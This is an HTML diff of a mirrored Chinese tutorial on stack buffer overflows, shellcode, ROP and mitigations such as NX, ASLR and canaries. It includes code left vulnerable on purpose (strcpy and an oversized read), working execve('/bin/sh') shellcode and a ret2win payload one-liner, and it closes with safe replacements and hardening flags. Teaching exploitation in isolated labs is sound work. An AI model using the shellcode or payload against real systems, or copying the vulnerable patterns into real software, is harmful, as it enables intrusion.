@@ -1,0 +1,693 @@
+<!DOCTYPE html>
+<html lang=zh>
+<head>
+  <meta charset="utf-8">
+  <meta http-equiv="X-UA-Compatible" content="IE=edge,chrome=1">
+  <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1, minimum-scale=1, user-scalable=no, minimal-ui">
+  <meta name="renderer" content="webkit">
+  <meta name="format-detection" content="telephone=no,email=no,adress=no">
+  <meta name="theme-color" content="#08a283" />
+  <title>汇编视角的安全：栈溢出、ROP 与缓解 | 麒麟科技</title>
+  <meta name="description" content="这篇写给会一点 C、却说不清「数组越界为什么能改返回地址」的…">
+  <meta property="og:type" content="article">
+  <meta property="og:title" content="汇编视角的安全：栈溢出、ROP 与缓解">
+  <meta property="og:url" content="https://www.pingquan.vip/security-basics/">
+  <meta property="og:site_name" content="麒麟科技">
+  <meta property="og:description" content="这篇写给会一点 C、却说不清「数组越界为什么能改返回地址」的…">
+  <meta property="og:locale" content="zh_CN">
+  <meta name="twitter:card" content="summary">
+  <link rel="canonical" href="https://www.pingquan.vip/security-basics/">
+  <link rel="icon" href="/favicon.png" type="image/x-icon">
+  <link rel="stylesheet" href="/css/style.css">
+  <style>
+    .article-entry img { max-width: 100%; height: auto; }
+    .article-entry figure { max-width: 100%; }
+    .article-entry iframe, .article-entry video { max-width: 100%; }
+    .article-title a { color: inherit; text-decoration: none; }
+    .article-title a:hover { color: #08a283; }
+    .gh-source-note {
+      margin: 0 0 22px; padding: 12px 16px; border-radius: 6px;
+      background: #eefaf6; border: 1px solid #c8eee3; color: #22645a;
+      font-size: 14px; line-height: 1.7;
+    }
+    .gh-source-note a { color: #08a283; font-weight: 600; }
+    .gh-hero {
+      margin: 0 0 24px; padding: 28px 30px; border-radius: 10px;
+      background: linear-gradient(120deg, #08a283 0%, #0ac29d 100%);
+      color: #fff;
+    }
+    .gh-hero h1 { margin: 0 0 10px; font-size: 30px; color: #fff; }
+    .gh-hero p { margin: 0; color: rgba(255,255,255,.9); line-height: 1.8; }
+    .gh-hero a { color: #fff; text-decoration: underline; }
+    .gh-grid { display: flex; flex-wrap: wrap; align-items: stretch; margin: 0 -1%; }
+    .gh-card {
+      flex: 0 0 31.33%; max-width: 31.33%; margin: 0 1% 22px; box-sizing: border-box;
+      display: flex; flex-direction: column; overflow: hidden;
+      background: #fff; border: 1px solid #edf0ef; border-radius: 8px;
+      box-shadow: 0 2px 8px rgba(0,0,0,.04); transition: box-shadow .2s, transform .2s;
+    }
+    .gh-card:hover { box-shadow: 0 8px 22px rgba(8,162,131,.14); transform: translateY(-2px); }
+    .gh-thumb { display: block; height: 140px; background: #f4f7f6; overflow: hidden; }
+    .gh-thumb img { width: 100%; height: 100%; object-fit: cover; display: block; }
+    .gh-body { display: flex; flex: 1; flex-direction: column; padding: 16px 18px 18px; }
+    .gh-body h2 { margin: 0 0 10px; font-size: 17px; line-height: 1.5; }
+    .gh-body h2 a { color: #1d2a27; }
+    .gh-body h2 a:hover { color: #08a283; }
+    .gh-meta { margin-bottom: 8px; color: #8b9a96; font-size: 12px; }
+    .gh-meta time { margin-right: 8px; }
+    .gh-tag {
+      display: inline-block; margin: 0 4px 4px 0; padding: 1px 8px;
+      border-radius: 10px; background: #eefaf6; color: #0a8f74; font-size: 12px;
+    }
+    .gh-excerpt {
+      display: -webkit-box; -webkit-line-clamp: 2; -webkit-box-orient: vertical;
+      overflow: hidden; min-height: 3.6em; flex: 1;
+      margin: 0 0 14px; color: #5d6b67; font-size: 13px; line-height: 1.8;
+    }
+    a.gh-excerpt { text-decoration: none; }
+    a.gh-excerpt:hover { color: #08a283; }
+    .gh-actions { display: flex; gap: 10px; flex-wrap: wrap; }
+    .gh-actions a {
+      padding: 6px 12px; border-radius: 4px; font-size: 13px;
+      border: 1px solid #08a283; color: #08a283;
+    }
+    .gh-actions a.primary { background: #08a283; color: #fff; }
+    .gh-paging {
+      display: flex; align-items: center; justify-content: space-between;
+      flex-wrap: wrap; gap: 10px; margin: 0 0 18px; padding: 10px 14px;
+      background: #fff; border: 1px solid #edf0ef; border-radius: 6px;
+      color: #6f7f7a; font-size: 13px;
+    }
+    .gh-paging.bottom { margin: 22px 0 0; }
+    .gh-paging-links a, .gh-paging-links span {
+      display: inline-block; min-width: 30px; margin-left: 5px; padding: 4px 8px;
+      border: 1px solid #dce7e4; border-radius: 4px; color: #0a8f74;
+      text-align: center; text-decoration: none;
+    }
+    .gh-paging-links a:hover { background: #eefaf6; }
+    .gh-paging-links .current { background: #08a283; border-color: #08a283; color: #fff; }
+    .gh-paging-links .disabled { color: #b9c4c1; border-color: #eef0ef; }
+    .gh-original-link { margin-top: 12px; color: #8b9a96; font-size: 12px; }
+    @media (max-width: 640px) {
+      .gh-hero { padding: 22px 20px; }
+      .gh-hero h1 { font-size: 24px; }
+      .gh-card { flex-basis: 100%; max-width: 100%; margin: 0 0 20px; }
+    }
+    @media (min-width: 641px) and (max-width: 1000px) {
+      .gh-card { flex-basis: 48%; max-width: 48%; }
+    }
+    @media (min-width: 1400px) {
+      .gh-card { flex-basis: 23%; max-width: 23%; }
+    }
+  </style>
+  <meta property="og:image" content="https://www.pingquan.vip/wp-content/uploads/2026/10/security-basics-diagram.png">
+  <meta property="article:published_time" content="2012-08-23T09:00:00">
+  <meta property="article:modified_time" content="2026-11-15T12:32:24">
+  <meta property="article:author" content="Mr.wang">
+  <meta property="article:tag" content="ASLR">
+  <meta property="article:tag" content="ROP">
+  <meta property="article:tag" content="安全">
+  <meta property="article:tag" content="栈溢出">
+  <meta property="article:tag" content="汇编">
+  <meta name="twitter:image" content="https://www.pingquan.vip/wp-content/uploads/2026/10/security-basics-diagram.png">
+</head>
+
+<body class="no-sidebar main-center theme-green" itemscope itemtype="http://schema.org/WebPage">
+<header class="header" itemscope itemtype="http://schema.org/WPHeader">
+  <div class="slimContent">
+    <div class="navbar-header">
+      
+      
+      <div class="profile-block text-center">
+        <a id="avatar" href="https://www.pingquan.vip/" target="_blank" rel="noopener">
+          <img class="img-circle img-rotate" src="/images/avatar.jpg" width="200" height="200">
+        </a>
+        <h2 id="name" class="hidden-xs hidden-sm"><a href="https://www.pingquan.vip/" target="_blank" rel="noopener">一木科技</a></h2>
+        <h3 id="title" class="hidden-xs hidden-sm hidden-md"><a href="https://www.pingquan.vip/" target="_blank" rel="noopener">搜索、索引、数据与 AI 工程</a></h3>
+        <small id="location" class="text-muted hidden-xs hidden-sm"><a href="https://www.pingquan.vip/" target="_blank" rel="noopener"><i class="icon icon-map-marker"></i> 技术教程 · 开源工具评测 · 面试题库 · 学习路线</a></small>
+      </div>
+      
+      <div class="search" id="search-form-wrap">
+
+    <form class="search-form sidebar-form">
+        <div class="input-group">
+            <input type="text" class="search-form-input form-control" placeholder="搜索" />
+            <span class="input-group-btn">
+                <button type="submit" class="search-form-submit btn btn-flat" onclick="return false;"><i class="icon icon-search"></i></button>
+            </span>
+        </div>
+    </form>
+    <div class="ins-search">
+  <div class="ins-search-mask"></div>
+  <div class="ins-search-container">
+    <div class="ins-input-wrapper">
+      <input type="text" class="ins-search-input" placeholder="想要查找什么..." x-webkit-speech />
+      <button type="button" class="close ins-close ins-selectable" data-dismiss="modal" aria-label="Close"><span aria-hidden="true">×</span></button>
+    </div>
+    <div class="ins-section-wrapper">
+      <div class="ins-section-container"></div>
+    </div>
+  </div>
+</div>
+
+
+</div>
+      <button class="navbar-toggle collapsed" type="button" data-toggle="collapse" data-target="#main-navbar" aria-controls="main-navbar" aria-expanded="false">
+        <span class="sr-only">Toggle navigation</span>
+        <span class="icon-bar"></span>
+        <span class="icon-bar"></span>
+        <span class="icon-bar"></span>
+      </button>
+    </div>
+    <nav id="main-navbar" class="collapse navbar-collapse" itemscope itemtype="http://schema.org/SiteNavigationElement" role="navigation">
+      <ul class="nav navbar-nav main-nav menu-highlight">
+        
+        
+        <li class="menu-item menu-item-home">
+          <a href="/.">
+            
+            <i class="icon icon-home-fill"></i>
+            
+            <span class="menu-title">首页</span>
+          </a>
+        </li>
+        
+        <li class="menu-item menu-item-github-hot">
+          <a href="/categories/%E7%83%AD%E9%97%A8%E7%B2%BE%E9%80%89/github%E7%83%AD%E9%97%A8%E6%8E%A8%E8%8D%90/%E6%96%87%E7%AB%A0/">
+            
+            <i class="icon icon-github"></i>
+            
+            <span class="menu-title">GitHub热门</span>
+          </a>
+        </li>
+        
+        
+        
+        <li class="menu-item menu-item-archives">
+          <a href="/archives">
+            
+            <i class="icon icon-archives-fill"></i>
+            
+            <span class="menu-title">归档</span>
+          </a>
+        </li>
+        
+        
+        <li class="menu-item menu-item-categories">
+          <a href="/categories">
+            
+            <i class="icon icon-folder"></i>
+            
+            <span class="menu-title">分类</span>
+          </a>
+        </li>
+        
+        
+        <li class="menu-item menu-item-books">
+          <a href="/books">
+            
+            <i class="icon icon-book-fill"></i>
+            
+            <span class="menu-title">书单</span>
+          </a>
+        </li>
+        
+        
+        <li class="menu-item menu-item-links">
+          <a href="/links">
+            
+            <i class="icon icon-friendship"></i>
+            
+            <span class="menu-title">友链</span>
+          </a>
+        </li>
+        
+        
+        <li class="menu-item menu-item-about">
+          <a href="/about">
+            
+            <i class="icon icon-cup-fill"></i>
+            
+            <span class="menu-title">关于</span>
+          </a>
+        </li>
+        
+      </ul>
+      
+	
+    <ul class="social-links">
+    	
+        <li><a href="https://github.com/cofess" target="_blank" title="Github" data-toggle=tooltip data-placement=top><i class="icon icon-github"></i></a></li>
+        
+        <li><a href="http://weibo.com/cofess" target="_blank" title="Weibo" data-toggle=tooltip data-placement=top><i class="icon icon-weibo"></i></a></li>
+        
+        <li><a href="https://twitter.com/iwebued" target="_blank" title="Twitter" data-toggle=tooltip data-placement=top><i class="icon icon-twitter"></i></a></li>
+        
+        <li><a href="https://www.behance.net/cofess" target="_blank" title="Behance" data-toggle=tooltip data-placement=top><i class="icon icon-behance"></i></a></li>
+        
+        <li><a href="/atom.xml" target="_blank" title="Rss" data-toggle=tooltip data-placement=top><i class="icon icon-rss"></i></a></li>
+        
+    </ul>
+
+    </nav>
+  </div>
+</header>
+
+<main class="main" role="main">
+  <div class="content">
+  <article id="post-48057" class="article article-type-post" itemscope itemtype="http://schema.org/BlogPosting">
+    <div class="article-header">
+      <h1 class="article-title" itemprop="name"><a href="https://www.pingquan.vip/security-basics/" target="_blank" rel="noopener" title="在 www.pingquan.vip 查看原文">汇编视角的安全：栈溢出、ROP 与缓解</a></h1>
+      <div class="article-meta">
+        <span class="article-date">
+          <i class="icon icon-calendar-check"></i>
+          <a class="article-date" href="https://www.pingquan.vip/security-basics/" target="_blank">
+            <time datetime="2012-08-23T09:00:00" itemprop="datePublished">2012-08-23</time>
+          </a>
+        </span>
+        <span class="article-category">
+          <i class="icon icon-folder"></i> <a class="article-category-link" href="https://www.pingquan.vip/category/%e7%bc%96%e7%a8%8b/" target="_blank">编程</a>►<a class="article-category-link" href="https://www.pingquan.vip/category/%e7%bc%96%e7%a8%8b/%e7%bc%96%e7%a8%8b%e8%af%ad%e8%a8%80/" target="_blank">编程语言</a>
+        </span>
+        <span class="article-tag">
+          <i class="icon icon-tags"></i>
+          <a class="article-tag-link-link" href="https://www.pingquan.vip/tag/aslr/" rel="tag" target="_blank">ASLR</a> <a class="article-tag-link-link" href="https://www.pingquan.vip/tag/rop/" rel="tag" target="_blank">ROP</a> <a class="article-tag-link-link" href="https://www.pingquan.vip/tag/%e5%ae%89%e5%85%a8/" rel="tag" target="_blank">安全</a> <a class="article-tag-link-link" href="https://www.pingquan.vip/tag/%e6%a0%88%e6%ba%a2%e5%87%ba/" rel="tag" target="_blank">栈溢出</a> <a class="article-tag-link-link" href="https://www.pingquan.vip/tag/%e6%b1%87%e7%bc%96/" rel="tag" target="_blank">汇编</a> 
+        </span>
+        <span class="post-comment">
+          <i class="icon icon-link"></i>
+          <a class="article-comment-link" href="https://www.pingquan.vip/security-basics/" target="_blank" rel="noopener">源站原文</a>
+        </span>
+      </div>
+    </div>
+    <div class="article-entry marked-body" itemprop="articleBody">
+      <div class="gh-source-note">
+        <i class="icon icon-link"></i> 本文同步自 <a href="https://www.pingquan.vip/security-basics/" target="_blank" rel="noopener">www.pingquan.vip</a>，正文中的链接与图片均指向源站。点击 <a href="https://www.pingquan.vip/security-basics/" target="_blank" rel="noopener">查看原文</a>。
+      </div>
+      <p><em>这篇写给会一点 C、却说不清「数组越界为什么能改返回地址」的读者：从栈帧讲到 shellcode、ROP，再逐一看清 NX、ASLR、Canary 各挡哪一步。所有实验都只应在隔离环境里做。</em></p>
+</p>
+<h2>学完你能做什么</h2>
+<ul>
+<li>能根据函数序言画出 <code>[rbp]</code> 与 <code>[rbp+8]</code>，说明 64 字节缓冲区通常为何要写 72 字节才碰到返回地址。</li>
+<li>能用 <code>objdump</code> 验证真实偏移，而不是把 72 当成固定常数。</li>
+<li>能解释 NX 为什么让 shellcode 失效、ROP 为什么仍可能成功。</li>
+<li>能识别“开了保护就等于修好漏洞”的误区，写出带边界检查且默认加固的程序。</li>
+</ul>
+<figure style="margin:1.8rem 0;text-align:center">
+<img src="https://www.pingquan.vip/wp-content/uploads/2026/10/security-basics-diagram.png" alt="先建立直觉：返回地址只是栈上的一张便签（示意图）" width="2000" height="1352" loading="lazy" decoding="async" style="max-width:100%;height:auto;border:1px solid #e3e6ea;border-radius:10px"><figcaption style="margin-top:.6rem;font-size:.92em;color:#62707c">图：先建立直觉：返回地址只是栈上的一张便签</figcaption></figure>
+</p>
+<h2>先建立直觉：返回地址只是栈上的一张便签</h2>
+<p>C 标准并不规定栈帧长什么样。Linux x86-64 的 System V ABI 规定的是调用约定：前几个整型参数放在 <code>rdi</code>、<code>rsi</code> 等寄存器，返回值放在 <code>rax</code>，调用前后栈要对齐。局部变量具体怎么排，是编译器决定的。</p>
+<p>一次调用通常这样发生：<code>call</code> 先把“下一条指令的地址”压栈，再跳到被调函数；被调函数的典型序言是 <code>push rbp</code>、<code>mov rbp,rsp</code>、<code>sub rsp,N</code>。于是在常见布局里，高地址到低地址依次是：</p>
+<pre data-no-enhance="1"><code>[rbp+8]      返回地址
+[rbp]        调用者的 rbp
+[rbp-0x40]   buf[0] …… buf[63]</code></pre>
+<p>栈向低地址增长，而数组下标增大却向高地址写。把栈想成一张从下往上填的表格，缓冲区的格子写完后，下一格正好是“回到哪里”的便签。真实服务把 HTTP 头复制进固定大小的栈数组时，超长头就可能改到这张便签。</p>
+<details>
+<summary>先想 10 秒：栈向低地址增长，为什么越界反而写到高位？</summary>
+<p>分配缓冲区时，栈指针向下让出 64 字节，所以 <code>buf</code> 从 <code>rbp-64</code> 附近开始；数组下标增大却把地址加回去。<code>buf[63]</code> 在 <code>rbp-1</code>，<code>buf[64]</code> 正好落到 <code>[rbp]</code>，再往后就是 <code>[rbp+8]</code> 的返回地址。</p>
+</details>
+<table>
+<thead>
+<tr>
+<th>栈上对象</th>
+<th>典型相对 rbp</th>
+<th>常见内容</th>
+<th>越界写入后的影响</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>buf[0..63]</td>
+<td>rbp-0x40 到 rbp-1</td>
+<td>64 字节局部数组</td>
+<td>仍处于缓冲区内；下标 0~63 合法</td>
+</tr>
+<tr>
+<td>buf[64..71]</td>
+<td>rbp 到 rbp+7</td>
+<td>保存的调用者 rbp</td>
+<td>破坏帧指针；可能暂时不崩，但后续访问局部变量和返回路径会出错</td>
+</tr>
+<tr>
+<td>buf[72..79]</td>
+<td>rbp+8 到 rbp+15</td>
+<td>函数返回地址</td>
+<td>函数执行 ret 时跳到被写入的地址；前 72 字节只是填充</td>
+</tr>
+<tr>
+<td>buf[80..]</td>
+<td>rbp+16 起</td>
+<td>第 7 个及之后的栈参数</td>
+<td>可能改写调用者传入的栈参数；具体位置随调用约定和编译器变化</td>
+</tr>
+</tbody>
+</table>
+<p>口诀：64 字节填满 buf，8 字节覆盖旧 rbp，再往后 8 字节才是返回地址；实际偏移必须用反汇编确认。</p>
+</p>
+<h2>从最简单的用法开始：故意关掉防护看一次</h2>
+<p>下面故意让输入阶段安全、复制阶段危险：<code>fgets</code> 限制了读入量，<code>strcpy</code> 却不知道目标缓冲区只有 64 字节。</p>
+<pre data-no-enhance="1"><code class="language-c">#include &lt;stdio.h&gt;
+#include &lt;string.h&gt;
+
+static char input[256];
+
+__attribute__((noinline))
+static void vulnerable(void) {
+    char buf[64];
+    strcpy(buf, input);
+    puts(buf);
+}
+
+int main(void) {
+    if (!fgets(input, sizeof input, stdin)) return 1;
+    vulnerable();
+    return 0;
+}</code></pre>
+<p>在隔离目录里编译、查看反汇编并输入 80 个 <code>A</code>：</p>
+<pre data-no-enhance="1"><code class="language-bash">gcc -O0 -g -U_FORTIFY_SOURCE -fno-stack-protector -no-pie -z noexecstack \
+    -o vuln vuln.c
+objdump -d -Mintel vuln | sed -n '/&lt;vulnerable&gt;:/,+18p'
+python3 -c 'print("A"*80, end="")' | ./vuln
+echo $?</code></pre>
+<p>预期结果是程序崩溃，退出码为 <code>139</code>。终端里可能先看到一长串 <code>A</code>；非交互环境也可能因为标准输出缓冲未刷新而什么都不显示，但崩溃本身就说明返回路径已被改写。</p>
+<p><code>noinline</code> 让函数保留独立栈帧；<code>fgets</code> 只限制了读入 <code>input</code> 的大小，真正的问题是 <code>strcpy</code> 不接收 <code>buf</code> 的容量。反汇编里通常能看到 <code>lea rax,[rbp-0x40]</code> 和 <code>call strcpy@plt</code>，证明 <code>buf</code> 在 <code>rbp</code> 下方 64 字节。</p>
+<p>没有 canary 和对齐填充时，64 字节缓冲区加 8 字节旧 <code>rbp</code>，写满 72 字节就到达返回地址；80 个 <code>A</code> 会把返回地址改成 <code>0x4141414141414141</code>。但偏移会受对齐、canary、优化级别和 <code>omit-frame-pointer</code> 影响，因此必须看反汇编，不能死记 72。</p>
+</p>
+<h2>再往下看：机器如何执行，三道防线又挡在哪</h2>
+<h3>Shellcode：把数据当指令</h3>
+<p><em>Shellcode</em> 是一段被当作数据注入、随后被 CPU 当指令执行的机器码。CPU 不检查“这是数据还是代码”，它只看 <code>rip</code> 指向的页是否可执行。下面用 NASM 写一个 Linux x86-64 的 <code>execve("/bin/sh", NULL, NULL)</code>：</p>
+<pre data-no-enhance="1"><code class="language-asm">BITS 64
+default rel
+
+section .text
+global _start
+
+_start:
+    xor eax, eax
+    push rax
+    mov rbx, 0x68732f6e69622f
+    push rbx
+    mov rdi, rsp
+    push rax
+    push rdi
+    mov rsi, rsp
+    xor edx, edx
+    mov al, 59
+    syscall</code></pre>
+<p>在 Linux x86-64 本地实验环境拼装：</p>
+<pre data-no-enhance="1"><code class="language-bash">nasm -f elf64 shell.asm -o shell.o
+ld -o shell shell.o
+./shell</code></pre>
+<p>逐行看：<code>xor eax,eax</code> 得到 0，压栈作为字符串终止符；<code>mov rbx,0x68732f6e69622f</code> 按小端序得到 <code>"/bin/sh"</code>，压栈后让 <code>rdi</code> 指向它；再压入 0 和字符串指针，得到 <code>argv={ptr,NULL}</code>，<code>rsi</code> 指向这个数组，<code>rdx</code> 置 0；<code>rax=59</code> 是 <code>execve</code> 的系统调用号，<code>syscall</code> 进入内核。</p>
+<p>这段代码不依赖固定地址，但真实注入仍要避开 0 字节、换行等坏字符，并先泄露缓冲区地址。若栈所在页没有执行权限，跳到缓冲区就会触发 <code>SIGSEGV</code>，这正是 NX 的作用。</p>
+<h3>NX、ASLR、Canary：三道门不是同一道门</h3>
+<p>Canary 像在表格末尾盖骑缝章：它通常放在局部变量和返回地址之间，函数返回前比较 <code>fs:0x28</code>，不匹配就调用 <code>__stack_chk_fail</code>。它检查的是“有没有连续写到返回地址”，不是保证程序没有越界。</p>
+<table>
+<thead>
+<tr>
+<th>维度</th>
+<th>NX</th>
+<th>ASLR</th>
+<th>Canary</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>挡住什么</td>
+<td>执行栈或堆里的注入字节</td>
+<td>直接猜中代码、栈、堆、mmap 的地址</td>
+<td>连续覆盖到返回地址前先破坏哨兵值</td>
+</tr>
+<tr>
+<td>怎么实现</td>
+<td>页表 NX 位；违规访问触发 SIGSEGV</td>
+<td>随机化栈、mmap、堆和 PIE 的基址</td>
+<td>局部变量与返回地址之间放值，返回前比较 <code>fs:0x28</code></td>
+</tr>
+<tr>
+<td>怎么绕过</td>
+<td>ROP 复用已有可执行页里的 gadget</td>
+<td>信息泄露、暴力猜、只覆盖部分地址</td>
+<td>泄露或猜中 canary、改写非相邻指针、在检查前触发异常</td>
+</tr>
+</tbody>
+</table>
+<p>口诀：<strong>Canary 查改动，NX 禁新指令，ASLR 藏地址；三道门各管一段，谁都替代不了长度检查。</strong></p>
+<p>常见错误是把缓解当修复：开了 Canary 不等于安全，ASLR 不等于绝对随机，NX 也不等于“不能攻击”。格式化字符串漏洞还能泄露 canary 或代码地址，根因仍然是复制时没有检查容量。</p>
+<details>
+<summary>先想 10 秒：NX 已经禁止执行栈，为什么 ROP 还能调用已有函数？</summary>
+<p>因为 ROP 不再执行注入的机器码，而是让 <code>ret</code> 跳到程序本来就有的可执行函数或 gadget。NX 只决定哪些页能当指令读，不阻止“跳去已有代码”。</p>
+</details>
+</p>
+<h2>实战：借现成代码串成 ROP</h2>
+<p>ROP 不注入新代码，而是复用程序里以 <code>ret</code> 结尾的小片段（<em>gadget</em>），把栈当成“跳转表”。例如 <code>pop rdi; ret</code> 会把栈顶下一个值装进 <code>rdi</code>，再跳到下一个地址，因此可以构造“填充 → gadget → 参数 → <code>system</code>”的链。只有一跳的 ret2win 是最简单的退化成 ROP：先证明返回地址可控。</p>
+<pre data-no-enhance="1"><code class="language-c">#include &lt;stdio.h&gt;
+#include &lt;stdlib.h&gt;
+#include &lt;unistd.h&gt;
+
+__asm__(".text\n.global ret_gadget\nret_gadget:\n    ret\n");
+
+__attribute__((noinline, used))
+void win(void) {
+    puts("control flow hijacked");
+    exit(0);
+}
+
+__attribute__((noinline))
+static void vulnerable(void) {
+    char buf[64];
+    read(STDIN_FILENO, buf, 128);
+}
+
+int main(void) {
+    vulnerable();
+    return 0;
+}</code></pre>
+<p>编译后，用 72 字节填充到达返回地址，再放一个 <code>ret</code> gadget 和一个 <code>win</code> 地址：</p>
+<pre data-no-enhance="1"><code class="language-bash">gcc -O0 -U_FORTIFY_SOURCE -fno-stack-protector -no-pie -z noexecstack \
+    -o ret2win ret2win.c
+export WIN=$(nm ret2win | awk '$3=="win"{print $1}')
+export RET=$(nm ret2win | awk '$3=="ret_gadget"{print $1}')
+python3 -c 'import os,struct,sys; sys.stdout.buffer.write(b"A"*72+struct.pack("&lt;Q",int(os.environ["RET"],16))+struct.pack("&lt;Q",int(os.environ["WIN"],16)))' | ./ret2win</code></pre>
+<p>预期输出：</p>
+<pre data-no-enhance="1"><code>control flow hijacked</code></pre>
+<p><code>read</code> 把 128 字节读进 64 字节缓冲区，是第二个根因。72 字节后先跳到只执行 <code>ret</code> 的 gadget，再进入 <code>win</code>：多出的这一跳修正了栈的 16 字节对齐，避免 <code>win</code> 里的库函数因对齐错误崩溃。</p>
+<p>这里 <code>nm</code> 取符号地址，Python 按小端打包。若开启 PIE 与 ASLR，这些地址每次都会变，攻击者要先泄露地址；CET 的影子栈和 IBT 还会进一步提高门槛。</p>
+</p>
+<h2>易错点（先错后对）</h2>
+<ul>
+<li><strong>把保护当修复：</strong>开启 Canary、NX、ASLR 后仍可能被信息泄露、暴力猜或 ROP 绕过。正确做法是先修掉缺失的长度检查，再叠加纵深防御。</li>
+<li><strong>以为 <code>strncpy</code> 万能：</strong>源串不短于目标容量时，它可能不补 <code>'\0'</code>，后续打印或复制会继续越界。改用 <code>snprintf</code>，或显式补终止符。</li>
+<li><strong>只看“没崩溃”：</strong>C 标准把越界定为未定义行为，<code>-O2</code> 可以假设它不发生并删掉相关检查。实验消失不等于安全，而是未定义行为被优化器利用了。</li>
+<li><strong>背 72 字节：</strong>对齐、canary、优化和 <code>omit-frame-pointer</code> 都会改变布局。每次都应用 <code>objdump</code> 确认真实偏移。</li>
+</ul>
+<table>
+<thead>
+<tr>
+<th>危险用法</th>
+<th>为什么危险</th>
+<th>推荐替代</th>
+<th>还需要检查什么</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>gets(buf)</td>
+<td>不接收目标容量，无法限制读入长度</td>
+<td>fgets(buf, sizeof buf, stdin)</td>
+<td>确认返回值非 NULL；处理过长输入；需要时去掉换行符</td>
+</tr>
+<tr>
+<td>strcpy(dst, src)</td>
+<td>只按源串长度复制，不知道 dst 有多大</td>
+<td>snprintf(dst, sizeof dst, &#8220;%s&#8221;, src)</td>
+<td>检查返回值是否不小于目标容量，判断是否发生截断；确认 dst 是数组而不是普通指针</td>
+</tr>
+<tr>
+<td>strcat(dst, src)</td>
+<td>不知道 dst 还剩多少空间</td>
+<td>snprintf(dst + len, sizeof dst &#8211; len, &#8220;%s&#8221;, src)</td>
+<td>先维护 len；确保 len 小于 sizeof dst，避免减法下溢</td>
+</tr>
+<tr>
+<td>sprintf(dst, fmt, &#8230;)</td>
+<td>格式化后的长度未受控制</td>
+<td>snprintf(dst, sizeof dst, fmt, &#8230;)</td>
+<td>同样检查截断；格式串尽量使用常量</td>
+</tr>
+<tr>
+<td>read(fd, buf, n) 后直接当字符串用</td>
+<td>读入长度可能超过缓冲区，且数据不一定有终止符</td>
+<td>read(fd, buf, sizeof buf)，并保存返回值</td>
+<td>用有符号类型接收返回值；检查 -1、0 和实际读入长度；需要字符串时补 &#8216;\0&#8217;</td>
+</tr>
+</tbody>
+</table>
+<p>口诀：先确认目标容量，再限制写入长度，最后处理截断与终止符；换了函数不等于自动安全。</p>
+</p>
+<h2>再深入一点：把防护做成默认</h2>
+<p>代码层禁用 <code>gets</code>、<code>strcpy</code>、<code>strcat</code>、<code>sprintf</code>；用 <code>fgets</code> 后去掉换行，用 <code>snprintf</code> 控制上限，用 <code>read</code> 时显式比较读入长度。编译层至少打开：</p>
+<pre data-no-enhance="1"><code class="language-bash">gcc -O2 -D_FORTIFY_SOURCE=2 -fstack-protector-strong -fPIE -pie \
+    -Wl,-z,relro,-z,now -Wl,-z,noexecstack -o app app.c</code></pre>
+<p>运行层使用最小权限、<code>seccomp</code>、不可执行内存和 W^X（同一页不同时可写又可执行），并及时打补丁；开发流程加入静态分析、模糊测试和代码审计。旧写法 <code>gets</code>、<code>strcpy</code>、<code>-no-pie</code>、<code>-z execstack</code>、<code>-fno-stack-protector</code> 只应出现在隔离实验中。新程序应默认使用 PIE、NX、Canary、FORTIFY 和 RELRO。</p>
+</p>
+<h2>一句话记住</h2>
+<blockquote>
+<p>C 写的是抽象，栈里躺着的是返回地址；溢出改的是执行路径，NX、ASLR、Canary 只是提高门槛，真正的修复永远是边界检查。</p>
+</blockquote>
+</p>
+<h2>延伸阅读</h2>
+<ul>
+<li><a href="https://refspecs.linuxbase.org/elf/x86_64-abi-0.99.pdf">System V ABI：x86-64 调用约定与栈对齐</a></li>
+<li><a href="https://cwe.mitre.org/data/definitions/121.html">CWE-121：栈缓冲区溢出</a></li>
+<li><a href="https://man7.org/linux/man-pages/man2/execve.2.html">Linux man-pages：execve(2)</a></li>
+</ul>
+<p><br />
+<!--wap-rights-decl:start--></p>
+<div class="wap-rights-decl" role="note">
+<div class="wap-rights-decl-title">⚠️ 版权声明</div>
+<p>本文为免费文章，欢迎转载。转载请注明出处：一木科技（https://www.pingquan.vip/security-basics/），并保留原文链接。</p>
+</div>
+<p><!--wap-rights-decl:end--></p>
+
+    </div>
+    <div class="article-footer">
+      <blockquote class="mt-2x">
+        <ul class="post-copyright list-unstyled">
+          <li class="post-copyright-link hidden-xs">
+            <strong>原文链接：</strong>
+            <a href="https://www.pingquan.vip/security-basics/" title="汇编视角的安全：栈溢出、ROP 与缓解" target="_blank" rel="external">https://www.pingquan.vip/security-basics/</a>
+          </li>
+          <li class="post-copyright-license">
+            <strong>本地镜像：</strong> <a href="/categories/%E8%AF%AD%E8%A8%80/c-c%E8%AF%AD%E8%A8%80/48057/">/categories/%E8%AF%AD%E8%A8%80/c-c%E8%AF%AD%E8%A8%80/48057/</a>
+          </li>
+          <li class="post-copyright-license">
+            <strong>版权声明：</strong> 本文内容来自 <a href="https://www.pingquan.vip" target="_blank" rel="external">www.pingquan.vip</a>，版权归原作者所有。
+          </li>
+        </ul>
+      </blockquote>
+    </div>
+  </article>
+
+  <nav class="bar bar-footer clearfix" data-stick-bottom>
+    <div class="bar-inner">
+      <ul class="pager pull-left">
+        <li class="prev"><a href="/categories/%E8%AF%AD%E8%A8%80/c-c%E8%AF%AD%E8%A8%80/48059/" title="从引导扇区到裸机：16 位实模式与启动流程"><i class="icon icon-angle-left" aria-hidden="true"></i><span>&nbsp;&nbsp;上一篇</span></a></li>
+        <li class="next"><a href="/categories/%E8%AF%AD%E8%A8%80/c-c%E8%AF%AD%E8%A8%80/48055/" title="读反汇编：编译器把 C 变成了什么"><span>下一篇&nbsp;&nbsp;</span><i class="icon icon-angle-right" aria-hidden="true"></i></a></li>
+      </ul>
+      <div class="bar-right">
+        <a href="/categories/%E8%AF%AD%E8%A8%80/c-c%E8%AF%AD%E8%A8%80/">返回分类列表</a>
+      </div>
+    </div>
+  </nav>
+  </div>
+</main>
+
+
+
+  <footer class="footer" itemscope itemtype="http://schema.org/WPFooter">
+	
+	
+    <ul class="social-links">
+    	
+        <li><a href="https://github.com/cofess" target="_blank" title="Github" data-toggle=tooltip data-placement=top><i class="icon icon-github"></i></a></li>
+        
+        <li><a href="http://weibo.com/cofess" target="_blank" title="Weibo" data-toggle=tooltip data-placement=top><i class="icon icon-weibo"></i></a></li>
+        
+        <li><a href="https://twitter.com/iwebued" target="_blank" title="Twitter" data-toggle=tooltip data-placement=top><i class="icon icon-twitter"></i></a></li>
+        
